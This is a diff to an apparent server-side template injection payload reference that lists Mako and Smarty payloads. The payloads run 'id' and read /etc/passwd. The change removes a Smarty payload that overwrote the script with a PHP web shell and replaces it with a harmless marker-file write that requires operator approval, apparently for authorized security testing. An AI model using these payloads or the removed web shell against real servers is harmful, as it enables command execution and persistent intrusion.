@@ -104,7 +104,8 @@ ${self.module.runtime.util.os.system("id")}
 ```php
 {system('id')}
 {system('cat /etc/passwd')}
-{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['cmd']); ?>",self::clearConfig())}
+{* file write: a persistent target change, operator approval first; never overwrite $SCRIPT_NAME *}
+{Smarty_Internal_Write_File::writeFile("vigil-<nonce>.php","<?php echo md5('vigil-<nonce>'); ?>",self::clearConfig())}
 ```
 
 ## Freemarker (Java)
